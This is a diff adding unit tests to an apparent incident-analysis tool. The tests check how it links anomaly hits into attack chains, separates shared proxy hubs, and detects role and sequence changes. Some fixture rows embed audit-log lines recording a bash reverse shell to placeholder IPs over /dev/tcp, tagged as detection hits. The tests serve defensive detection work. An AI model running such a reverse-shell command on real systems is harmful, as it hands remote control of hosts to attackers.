@@ -1707,6 +1707,7 @@ class StageDBehaviourAndHypothesesTests(unittest.TestCase):
                     bp = b_cut - (6 - i) * 600
                     con.execute("INSERT INTO ent_bin VALUES (?, '', 'host', 'srv01.example', ?, 2)", (run_id, bp))
                     con.execute("INSERT INTO kind_bin VALUES (?, '', ?, ?, 2)", (run_id, sg, bp))
+                    con.execute("INSERT INTO ent_kind_bin VALUES (?, '', 'srv01.example', ?, ?, 2)", (run_id, sg, bp))
                     if flip_role:
                         # srv01.example was ONLY a destination before cut; now it initiates to db01.example!
                         con.execute("INSERT INTO dir_bin VALUES ('wkstn01.example', 'srv01.example', 'conn', ?, '', ?, 2)", (run_id, bp))
@@ -1824,6 +1825,7 @@ class StageDBehaviourAndHypothesesTests(unittest.TestCase):
                     con.execute("INSERT INTO co_bin VALUES ('db01.example', 'srv01.example', ?, '', ?, 2)", (run_id, bp))
                     con.execute("INSERT INTO dir_bin VALUES ('wkstn01.example', 'srv01.example', 'conn', ?, '', ?, 2)", (run_id, bp))
                     con.execute("INSERT INTO kind_bin VALUES (?, '', ?, ?, 2)", (run_id, "sig_A" if i > 3 else "sig_B", bp))
+                    con.execute("INSERT INTO ent_kind_bin VALUES (?, '', 'srv01.example', ?, ?, 2)", (run_id, "sig_A" if i > 3 else "sig_B", bp))
                 if add_future:
                     for j in range(1, 20):
                         bf = b_cut + j * 60
@@ -1832,6 +1834,8 @@ class StageDBehaviourAndHypothesesTests(unittest.TestCase):
                         con.execute("INSERT INTO dir_bin VALUES ('srv01.example', 'db01.example', 'conn', ?, '', ?, 500)", (run_id, bf))
                         con.execute("INSERT INTO kind_bin VALUES (?, '', 'sig_B', ?, 500)", (run_id, bf))
                         con.execute("INSERT INTO kind_bin VALUES (?, '', 'sig_A', ?, 500)", (run_id, bf + 60))
+                        con.execute("INSERT INTO ent_kind_bin VALUES (?, '', 'srv01.example', 'sig_B', ?, 500)", (run_id, bf))
+                        con.execute("INSERT INTO ent_kind_bin VALUES (?, '', 'srv01.example', 'sig_A', ?, 500)", (run_id, bf + 60))
             con.close()
             ev_m = {
                 "anchor_id": "I1",
@@ -1881,6 +1885,419 @@ class StageDBehaviourAndHypothesesTests(unittest.TestCase):
             encoding="utf-8",
         )
         self.assertFalse(wb._report_is_valid_current(inv_v63, incident.REPORT_VERSION))
+
+    def test_27_1894j_shared_proxy_hub_does_not_merge_isolated_actors_into_confirmed(self):
+        """18.94 (1j): Two unrelated actors on different hosts, each with an effect from its own sourcetype,
+        both seen with one proxy IP that has >= 8 prior neighbours in co_bin strictly before the earlier
+        effect MUST stay TWO separate chains, never Confirmed/strong, with the second shown as unrelated."""
+        from voyager import mapper_store
+        from voyager.analyzers import anomalies as anom_mod, incident
+        from voyager.analyzers.auth import store as auth_store
+        from voyager.analyzers.incident import behaviour, workspace
+
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        inv = Path(tmp) / "hub_iso"
+        ed = inv / "entities"
+        ed.mkdir(parents=True)
+        (inv / "investigation.json").write_text('{"slug":"hub_iso","name":"Hub Iso"}', encoding="utf-8")
+        (ed / "case.json").write_text('{"seeds":[{"value":"srv01.example"},{"value":"srv02.example"}]}', encoding="utf-8")
+        dbp = ed / "mapper.db"
+        con = sqlite3.connect(dbp)
+        con.executescript(mapper_store.SCHEMA)
+        auth_store.create(con)
+        con.executescript(anom_mod.SCHEMA)
+
+        t0 = 1700300000.0
+        b0 = int(t0 // 60) * 60
+        proxy_ip = "198.51.100.99"
+        with con:
+            # Proxy IP has 10 distinct prior neighbours (>= HUB_MIN_PRIOR_NEIGHBOURS = 8) strictly before t0
+            for i in range(10):
+                con.execute(
+                    "INSERT INTO co_bin VALUES (?, ?, 'seeds/01_a/raw/net__proxy', '', ?, 5)",
+                    (proxy_ip, f"client{i:02d}.example", b0 - 3600 + i * 60),
+                )
+            con.execute("INSERT INTO anom_run VALUES (?, 'os1', 'audit')", ("seeds/01_a/raw/os1__audit",))
+            con.execute("INSERT INTO anom_run VALUES (?, 'os2', 'sysmon')", ("seeds/02_b/raw/os2__sysmon",))
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"hub_1", "seeds/01_a/raw/os1__audit", t0, "os1", "audit", "srv01.example", "unix.revshell",
+                 f'type=EXECVE msg=audit({t0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/{proxy_ip}/4441 0>&1"'),
+            )
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"hub_2", "seeds/02_b/raw/os2__sysmon", t0 + 120.0, "os2", "sysmon", "srv02.example", "unix.revshell",
+                 f'type=EXECVE msg=audit({t0 + 120.0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/{proxy_ip}/4442 0>&1"'),
+            )
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_a/raw/os1__audit", t0, t0))
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/02_b/raw/os2__sysmon", t0 + 120.0, t0 + 120.0))
+        con.close()
+
+        res, model, _, _ = incident.prepare(ed)
+        workspace.save(ed, res, model, title="Shared Proxy Hub")
+        snap = workspace.read(ed)
+        beh = snap.get("behaviour") or {}
+        lead = beh.get("lead") or {}
+        self.assertEqual(lead.get("independent_sources"), 1,
+                         f"shared proxy hub (>=8 prior neighbours) must NOT merge actors into 2 sources: {lead}")
+        self.assertNotEqual(lead.get("confidence"), "strong",
+                            f"hub-separated single-source chain must NOT be strong: {lead}")
+        self.assertFalse(str(lead.get("title") or "").lower().startswith("confirmed"),
+                         f"hub-separated single-source chain must NOT be Confirmed: {lead}")
+        unrelated = beh.get("unrelated") or []
+        self.assertEqual(len(unrelated), 1, f"second chain behind shared proxy must appear as unrelated: {beh}")
+        self.assertIn("srv02.example", json.dumps(unrelated[0]).lower())
+        ro = behaviour.read_behaviour_ro(dbp)
+        unrel_exps = [e for e in ro["explanations"] if e["kind"] == "unrelated"]
+        self.assertEqual(len(unrel_exps), 1)
+        self.assertEqual(unrel_exps[0]["independent_sources"], 1)
+
+    def test_28_1894k_non_hub_shared_ip_control_links_into_one_confirmed_chain(self):
+        """18.94 (1k): Control — exact same setup as (j), except the shared IP has only 2 prior neighbours
+        (< HUB_MIN_PRIOR_NEIGHBOURS = 8), so it MUST link into ONE chain with 2 sources and Confirmed."""
+        from voyager import mapper_store
+        from voyager.analyzers import anomalies as anom_mod, incident
+        from voyager.analyzers.auth import store as auth_store
+        from voyager.analyzers.incident import workspace
+
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        inv = Path(tmp) / "nonhub_lnk"
+        ed = inv / "entities"
+        ed.mkdir(parents=True)
+        (inv / "investigation.json").write_text('{"slug":"nonhub_lnk","name":"NonHub Link"}', encoding="utf-8")
+        (ed / "case.json").write_text('{"seeds":[{"value":"srv01.example"},{"value":"srv02.example"}]}', encoding="utf-8")
+        dbp = ed / "mapper.db"
+        con = sqlite3.connect(dbp)
+        con.executescript(mapper_store.SCHEMA)
+        auth_store.create(con)
+        con.executescript(anom_mod.SCHEMA)
+
+        t0 = 1700305000.0
+        b0 = int(t0 // 60) * 60
+        shared_ip = "198.51.100.98"
+        with con:
+            # Only 2 prior neighbours (< 8) -> NOT shared infrastructure
+            for i in range(2):
+                con.execute(
+                    "INSERT INTO co_bin VALUES (?, ?, 'seeds/01_a/raw/net__c2', '', ?, 2)",
+                    (shared_ip, f"peer{i:02d}.example", b0 - 3600 + i * 60),
+                )
+            con.execute("INSERT INTO anom_run VALUES (?, 'os1', 'audit')", ("seeds/01_a/raw/os1__audit",))
+            con.execute("INSERT INTO anom_run VALUES (?, 'os2', 'sysmon')", ("seeds/02_b/raw/os2__sysmon",))
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"nh_1", "seeds/01_a/raw/os1__audit", t0, "os1", "audit", "srv01.example", "unix.revshell",
+                 f'type=EXECVE msg=audit({t0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/{shared_ip}/4441 0>&1"'),
+            )
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"nh_2", "seeds/02_b/raw/os2__sysmon", t0 + 120.0, "os2", "sysmon", "srv02.example", "unix.revshell",
+                 f'type=EXECVE msg=audit({t0 + 120.0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/{shared_ip}/4442 0>&1"'),
+            )
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_a/raw/os1__audit", t0, t0))
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/02_b/raw/os2__sysmon", t0 + 120.0, t0 + 120.0))
+        con.close()
+
+        res, model, _, _ = incident.prepare(ed)
+        workspace.save(ed, res, model, title="Non-Hub Shared IP")
+        snap = workspace.read(ed)
+        beh = snap.get("behaviour") or {}
+        lead = beh.get("lead") or {}
+        self.assertEqual(lead.get("independent_sources"), 2, f"non-hub shared IP must link into 1 chain with 2 sources: {lead}")
+        self.assertEqual(lead.get("confidence"), "strong")
+        self.assertTrue(str(lead.get("title") or "").lower().startswith("confirmed"))
+        self.assertEqual(beh.get("unrelated") or [], [])
+
+    def test_29_1894l_supporting_facts_scoped_to_chain_and_uncapped(self):
+        """18.94 (2l): A supporting fact from an entity outside the lead chain must NOT appear in the lead's
+        reason, MUST appear in the unrelated chain's reason, and supporting facts must never be silently sliced at [:3]."""
+        from voyager import mapper_store
+        from voyager.analyzers import anomalies as anom_mod, incident
+        from voyager.analyzers.auth import store as auth_store
+        from voyager.analyzers.incident import behaviour, workspace
+
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        inv = Path(tmp) / "scoped_facts"
+        ed = inv / "entities"
+        ed.mkdir(parents=True)
+        (inv / "investigation.json").write_text('{"slug":"scoped_facts","name":"Scoped Facts"}', encoding="utf-8")
+        (ed / "case.json").write_text('{"seeds":[{"value":"srv01.example"},{"value":"srv02.example"}]}', encoding="utf-8")
+        dbp = ed / "mapper.db"
+        con = sqlite3.connect(dbp)
+        con.executescript(mapper_store.SCHEMA)
+        auth_store.create(con)
+        con.executescript(anom_mod.SCHEMA)
+
+        t0 = 1700310000.0
+        b0 = int(t0 // 60) * 60
+        b2 = int((t0 + 120.0) // 60) * 60
+        with con:
+            # srv01.example (lead): completely steady prior rate (2 events per 60s window, 2 in last window) -> NO supporting facts
+            for w_i in range(1, 8):
+                con.execute("INSERT INTO ent_bin VALUES ('seeds/01_a/raw/os1__audit', '', 'host', 'srv01.example', ?, 2)", (b0 - w_i * 60,))
+            # srv02.example (unrelated): 6 steady prior windows of 2 events, then sudden spike of 40 in [b2 - 60, b2) -> rate_change!
+            for w_i in range(2, 8):
+                con.execute("INSERT INTO ent_bin VALUES ('seeds/02_b/raw/os2__sysmon', '', 'host', 'srv02.example', ?, 2)", (b2 - w_i * 60,))
+            con.execute("INSERT INTO ent_bin VALUES ('seeds/02_b/raw/os2__sysmon', '', 'host', 'srv02.example', ?, 40)", (b2 - 60,))
+
+            con.execute("INSERT INTO anom_run VALUES (?, 'os1', 'audit')", ("seeds/01_a/raw/os1__audit",))
+            con.execute("INSERT INTO anom_run VALUES (?, 'os2', 'sysmon')", ("seeds/02_b/raw/os2__sysmon",))
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"sf_1", "seeds/01_a/raw/os1__audit", t0, "os1", "audit", "srv01.example", "unix.revshell",
+                 f'type=EXECVE msg=audit({t0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/198.51.100.85/4441 0>&1"'),
+            )
+            con.execute(
+                "INSERT INTO anom_hit (h, run, t, idx, st, host, rules, raw) VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (b"sf_2", "seeds/02_b/raw/os2__sysmon", t0 + 120.0, "os2", "sysmon", "srv02.example", "unix.revshell",
+                 f'type=EXECVE msg=audit({t0 + 120.0}:1): argc=3 a0="bash" a1="-i" a2=">& /dev/tcp/198.51.100.86/4442 0>&1"'),
+            )
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/01_a/raw/os1__audit", t0, t0))
+            con.execute("INSERT INTO pt VALUES (?, '', 1, ?, ?)", ("seeds/02_b/raw/os2__sysmon", t0 + 120.0, t0 + 120.0))
+        con.close()
+
+        res, model, _, _ = incident.prepare(ed)
+        workspace.save(ed, res, model, title="Scoped Facts")
+        snap = workspace.read(ed)
+        beh = snap.get("behaviour") or {}
+        ro = behaviour.read_behaviour_ro(dbp)
+        comp_exp = next(e for e in ro["explanations"] if e["kind"] == "compromise")
+        unrel_exp = next(e for e in ro["explanations"] if e["kind"] == "unrelated")
+
+        # Lead explanation MUST NOT mention srv02.example's supporting fact!
+        lead_text = (comp_exp["confidence_reason"] + " " + comp_exp["plain_summary"] + " " + comp_exp["meta_json"]).lower()
+        self.assertNotIn("srv02.example", lead_text,
+                         f"supporting fact from unrelated entity leaked into lead reason: {comp_exp}")
+        self.assertNotIn("rate change", lead_text,
+                         f"unrelated rate_change leaked into lead reason: {comp_exp}")
+
+        # Unrelated explanation MUST carry srv02.example's rate-change supporting fact (never counted as effect)!
+        unrel_text = (unrel_exp["confidence_reason"] + " " + unrel_exp["plain_summary"]).lower()
+        self.assertIn("rate change", unrel_text,
+                      f"unrelated chain's reason must include its own rate_change supporting fact: {unrel_exp}")
+        self.assertIn("srv02.example", unrel_text)
+        self.assertEqual(unrel_exp["observed_effects"], 1, "supporting fact must never be counted as an effect")
+        unrel_meta = json.loads(unrel_exp["meta_json"])
+        self.assertTrue(any("rate change" in s.lower() for s in unrel_meta.get("supporting_facts", ())),
+                        f"unrelated meta_json must keep its own supporting_facts: {unrel_meta}")
+        unrelated_ui = beh.get("unrelated") or []
+        self.assertEqual(len(unrelated_ui), 1)
+        self.assertIn("rate change", json.dumps(unrelated_ui[0]).lower())
+
+    def test_30_1894m_per_entity_same_source_ordered_sequence_no_cross_entity_leak(self):
+        """18.94 (3m): Two entities on the same source with different own event-kind orders:
+        ONLY the entity whose own order changed is flagged; the other entity's history never triggers it.
+        When per-entity kind order is unavailable for a source, emit no sequence claim and say 'not measured' in coverage."""
+        from voyager import mapper_store
+        from voyager.analyzers.incident import behaviour, temporal
+
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        ed = Path(tmp) / "entities"
+        ed.mkdir(parents=True)
+        dbp = ed / "mapper.db"
+        con = sqlite3.connect(dbp)
+        con.executescript(mapper_store.SCHEMA)
+
+        t_cut = 1700320000.0
+        b_cut = int(t_cut // 60) * 60
+        run_id = "seeds/01_m/raw/os__audit"
+        # host-a: alternating sig_A, sig_B, sig_A, sig_B, sig_A, sig_B (has seen B->A before cut!)
+        # host-b: monotone    sig_A, sig_A, sig_A, sig_B, sig_B, sig_B (NEVER saw B->A before cut!)
+        sigs_a = ["sig_A", "sig_B", "sig_A", "sig_B", "sig_A", "sig_B"]
+        sigs_b = ["sig_A", "sig_A", "sig_A", "sig_B", "sig_B", "sig_B"]
+        with con:
+            con.execute("INSERT INTO pt VALUES (?, '', 12, ?, ?)", (run_id, float(b_cut - 3600), t_cut))
+            for i in range(6):
+                bp = b_cut - (6 - i) * 600
+                con.execute("INSERT INTO ent_bin VALUES (?, '', 'host', 'host-a.example', ?, 1)", (run_id, bp))
+                con.execute("INSERT INTO ent_bin VALUES (?, '', 'host', 'host-b.example', ?, 1)", (run_id, bp))
+                con.execute("INSERT INTO ent_kind_bin VALUES (?, '', 'host-a.example', ?, ?, 1)", (run_id, sigs_a[i], bp))
+                con.execute("INSERT INTO ent_kind_bin VALUES (?, '', 'host-b.example', ?, ?, 1)", (run_id, sigs_b[i], bp))
+                # Global kind_bin mixes both entities in the same bins!
+                con.execute("INSERT OR IGNORE INTO kind_bin VALUES (?, '', ?, ?, 1)", (run_id, sigs_a[i], bp))
+                con.execute("INSERT OR IGNORE INTO kind_bin VALUES (?, '', ?, ?, 1)", (run_id, sigs_b[i], bp))
+        con.close()
+
+        ev_m = {
+            "anchor_id": "M1",
+            "observations": [
+                {"obs_id": "M1", "kind": "execution", "subject_typ": "host", "subject_val": "host-a.example",
+                 "target_typ": "host", "target_val": "host-a.example", "host": "host-a.example",
+                 "source": "os · audit", "time_kind": "point", "t0": t_cut, "t1": t_cut,
+                 "outcome": temporal.OUTCOME_EFFECT, "summary": "run a"},
+                {"obs_id": "M2", "kind": "execution", "subject_typ": "host", "subject_val": "host-b.example",
+                 "target_typ": "host", "target_val": "host-b.example", "host": "host-b.example",
+                 "source": "os · audit", "time_kind": "point", "t0": t_cut, "t1": t_cut,
+                 "outcome": temporal.OUTCOME_EFFECT, "summary": "run b"},
+            ],
+            "aliases": [], "links": [],
+            "inference": {"hypotheses": {}, "paths": [], "post_reset_uses": [], "search_incomplete": False},
+        }
+        out = behaviour.build_behaviour_and_hypotheses(
+            ed, {}, {"steps": [], "context": [], "creds": []}, ev_m,
+            {"episodes": [
+                {"id": "E1", "t": t_cut, "t1": t_cut + 60.0, "key_entities": ["host-a.example"],
+                 "hosts": ["host-a.example"], "kind_sigs": ["sig_A"], "source": "os · audit"},
+                {"id": "E2", "t": t_cut, "t1": t_cut + 60.0, "key_entities": ["host-b.example"],
+                 "hosts": ["host-b.example"], "kind_sigs": ["sig_A"], "source": "os · audit"},
+            ]},
+        )
+        row_a = next(r for r in out["behaviour"] if r["entity_val"].lower() == "host-a.example")
+        row_b = next(r for r in out["behaviour"] if r["entity_val"].lower() == "host-b.example")
+        meta_a = json.loads(row_a["meta_json"])
+        meta_b = json.loads(row_b["meta_json"])
+        self.assertFalse(meta_a.get("novel_transition"),
+                         f"host-a already saw B->A in its own history, must NOT be flagged: {meta_a}")
+        self.assertTrue(meta_b.get("novel_transition"),
+                        f"host-b never saw B->A in its own history, MUST be flagged: {meta_b}")
+
+        # Source with ONLY global kind_bin (no ent_kind_bin): must NOT infer sequence, must say 'not measured' in coverage
+        tmp2 = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp2, True)
+        ed2 = Path(tmp2) / "entities"
+        ed2.mkdir(parents=True)
+        dbp2 = ed2 / "mapper.db"
+        con2 = sqlite3.connect(dbp2)
+        con2.executescript(mapper_store.SCHEMA)
+        with con2:
+            con2.execute("INSERT INTO pt VALUES (?, '', 6, ?, ?)", (run_id, float(b_cut - 3600), t_cut))
+            for i, sg in enumerate(sigs_b):
+                bp = b_cut - (6 - i) * 600
+                con2.execute("INSERT INTO ent_bin VALUES (?, '', 'host', 'host-b.example', ?, 1)", (run_id, bp))
+                con2.execute("INSERT INTO kind_bin VALUES (?, '', ?, ?, 1)", (run_id, sg, bp))
+        con2.close()
+        out2 = behaviour.build_behaviour_and_hypotheses(
+            ed2, {}, {"steps": [], "context": [], "creds": []}, ev_m,
+            {"episodes": [{"id": "E2", "t": t_cut, "t1": t_cut + 60.0, "key_entities": ["host-b.example"],
+                           "hosts": ["host-b.example"], "kind_sigs": ["sig_A"], "source": "os · audit"}]},
+        )
+        row_b2 = next(r for r in out2["behaviour"] if r["entity_val"].lower() == "host-b.example")
+        self.assertFalse(json.loads(row_b2["meta_json"]).get("novel_transition"),
+                         "must NOT infer entity sequence from global kind_bin when ent_kind_bin is absent")
+        cov_txt = (out2.get("status_line", "") + " " + " ".join(out2.get("coverage_notes") or ())).lower()
+        self.assertIn("not measured", cov_txt, f"missing per-entity sequence must report 'not measured' in coverage: {out2}")
+
+    def test_31_1894n_canonical_role_direction_from_rawsink_and_unmeasured_source_coverage(self):
+        """18.94 (4n + REPORT_VERSION 65):
+          - RawSink derives dir_bin ONLY from canonical family role fields (src/dst host or IP, subject/target account),
+            NEVER from Splunk's reporting host.
+          - A host that was only a destination in prior canonical events becomes a source and is flagged.
+          - A source without canonical role fields records NO dir_bin rows, makes NO role claim, and reports
+            'role not measured' in coverage.
+          - REPORT_VERSION >= 65 rejects stored v64."""
+        from voyager import mapper_store
+        from voyager.analyzers import incident
+        from voyager.analyzers.incident import behaviour, temporal
+        from app.services import workbench as wb
+
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp, True)
+        ed = Path(tmp) / "entities"
+        (ed / "seeds" / "01_srv02" / "raw" / "win__sec").mkdir(parents=True)
+        (ed / "seeds" / "01_srv02" / "raw" / "app__worker").mkdir(parents=True)
+        (ed / "case.json").write_text('{"seeds":[{"value":"srv02.example","slug":"01_srv02"}]}', encoding="utf-8")
+
+        t_cut = 1700330000.0
+        # 1. Ingest prior canonical Windows events where srv02.example is ONLY a destination (ComputerName=srv02.example,
+        #    WorkstationName=wkstn01.example) while Splunk reporting host is collector01.example!
+        win_dir = ed / "seeds" / "01_srv02" / "raw" / "win__sec"
+        win_sink = mapper_store.RawSink(ed, win_dir, {"index": "win", "sourcetype": "XmlWinEventLog:Security"})
+        try:
+            win_sink.begin({"n": 1, "earliest": int(t_cut - 3600), "latest": int(t_cut)})
+            win_rows = [
+                {
+                    "_time": t_cut - (4 - i) * 600.0,
+                    "host": "collector01.example",
+                    "index": "win",
+                    "sourcetype": "XmlWinEventLog:Security",
+                    "_raw": (
+                        f"EventCode=4624 ComputerName=srv02.example WorkstationName=wkstn01.example "
+                        f"TargetUserName=user_r TargetDomainName=CORP IpAddress=198.51.100.10 LogonType=3 seq={i}"
+                    ),
+                }
+                for i in range(4)
+            ]
+            win_sink.rows(win_rows)
+            win_sink.commit({"n": 1, "earliest": int(t_cut - 3600), "latest": int(t_cut)}, len(win_rows))
+        finally:
+            win_sink.close()
+
+        # 2. Ingest prior App log events (NO canonical dst/src role fields!) with reporting host app01.example
+        app_dir = ed / "seeds" / "01_srv02" / "raw" / "app__worker"
+        app_sink = mapper_store.RawSink(ed, app_dir, {"index": "app", "sourcetype": "app:worker"})
+        try:
+            app_sink.begin({"n": 1, "earliest": int(t_cut - 3600), "latest": int(t_cut)})
+            app_rows = [
+                {
+                    "_time": t_cut - (4 - i) * 600.0,
+                    "host": "app01.example",
+                    "index": "app",
+                    "sourcetype": "app:worker",
+                    "_raw": f"2026-12-15T10:0{i}:00Z INFO component=worker user=user_app message=srv02.example_batch_{i}",
+                }
+                for i in range(4)
+            ]
+            app_sink.rows(app_rows)
+            app_sink.commit({"n": 1, "earliest": int(t_cut - 3600), "latest": int(t_cut)}, len(app_rows))
+        finally:
+            app_sink.close()
+
+        dbp = ed / "mapper.db"
+        con = sqlite3.connect(dbp)
+        dir_rows = con.execute("SELECT src, dst, role, run FROM dir_bin").fetchall()
+        con.close()
+        # Verify canonical src->dst recorded for win__sec, NEVER reporting host collector01.example or app01.example!
+        self.assertTrue(any(s == "wkstn01.example" and d == "srv02.example" for s, d, _r, _run in dir_rows),
+                        f"dir_bin must record canonical workstation -> computer: {dir_rows}")
+        self.assertFalse(any("collector01.example" in (s, d) for s, d, _r, _run in dir_rows),
+                         f"reporting host collector01.example must NOT be used as direction: {dir_rows}")
+        self.assertFalse(any("app__worker" in run_v for _s, _d, _r, run_v in dir_rows),
+                         f"source without canonical role fields must record ZERO dir_bin rows: {dir_rows}")
+
+        # Now srv02.example acts as source toward dc01.example at t_cut -> MUST flag role_change!
+        # And user_app -> app01.example (from app__worker with no role fields) -> NO role_change + 'role not measured'!
+        ev_m = {
+            "anchor_id": "N1",
+            "observations": [
+                {"obs_id": "N1", "kind": "logon", "subject_typ": "host", "subject_val": "srv02.example",
+                 "target_typ": "host", "target_val": "dc01.example", "host": "dc01.example",
+                 "source": "win · XmlWinEventLog:Security", "time_kind": "point", "t0": t_cut, "t1": t_cut,
+                 "outcome": temporal.OUTCOME_EFFECT, "summary": "logon"},
+                {"obs_id": "N2", "kind": "logon", "subject_typ": "account", "subject_val": "user_app",
+                 "target_typ": "host", "target_val": "app01.example", "host": "app01.example",
+                 "source": "app · app:worker", "time_kind": "point", "t0": t_cut, "t1": t_cut,
+                 "outcome": temporal.OUTCOME_EFFECT, "summary": "batch"},
+            ],
+            "aliases": [], "links": [],
+            "inference": {"hypotheses": {}, "paths": [], "post_reset_uses": [], "search_incomplete": False},
+        }
+        out = behaviour.build_behaviour_and_hypotheses(ed, {}, {"steps": [], "context": [], "creds": []}, ev_m, {})
+        row_srv02 = next(r for r in out["behaviour"] if r["entity_val"].lower() == "srv02.example")
+        row_app = next(r for r in out["behaviour"] if r["entity_val"].lower() == "user_app")
+        self.assertTrue(json.loads(row_srv02["meta_json"]).get("role_change"),
+                        f"destination-only host becoming canonical source MUST flag role_change: {row_srv02}")
+        self.assertFalse(json.loads(row_app["meta_json"]).get("role_change"),
+                         f"source without role fields must NOT claim role_change: {row_app}")
+        cov_txt = (out.get("status_line", "") + " " + " ".join(out.get("coverage_notes") or ())).lower()
+        self.assertIn("role not measured", cov_txt,
+                      f"source without canonical role fields must report 'role not measured' in coverage: {out}")
+
+        # REPORT_VERSION >= 65 rejects stored v64
+        self.assertGreaterEqual(incident.REPORT_VERSION, 65)
+        tmp_v64 = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, tmp_v64, True)
+        inv_v64 = Path(tmp_v64) / "v64"
+        ed_v64 = inv_v64 / "entities"
+        ed_v64.mkdir(parents=True)
+        (ed_v64 / "incident_report.html").write_text(
+            '<!doctype html><meta name="voyager-report" content="64"><title>Old</title>' + (" " * 600) + "</html>",
+            encoding="utf-8",
+        )
+        self.assertFalse(wb._report_is_valid_current(inv_v64, incident.REPORT_VERSION))
 
 
 if __name__ == "__main__":
